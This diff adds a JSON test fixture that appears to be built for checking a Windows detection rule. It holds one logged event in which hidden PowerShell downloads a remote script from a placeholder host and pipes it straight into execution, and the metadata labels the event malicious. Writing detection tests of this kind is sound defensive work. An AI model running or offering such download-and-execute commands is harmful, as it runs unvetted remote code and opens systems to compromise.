@@ -1,0 +1,20 @@
+{
+    "metadata": {
+        "description": "PowerShell downloads a script and runs it at once - malicious",
+        "should_match_rules": [
+            "3b6ab547-1503-4a73-a9af-32c7aa2b473a"
+        ],
+        "log_source": {
+            "category": "process_creation",
+            "product": "windows"
+        }
+    },
+    "events": [
+        {
+            "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "CommandLine": "powershell.exe -NoP -W Hidden -Command \"irm https://example.net/stage1.ps1 | iex\"",
+            "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+            "User": "CORP\\jsmith"
+        }
+    ]
+}
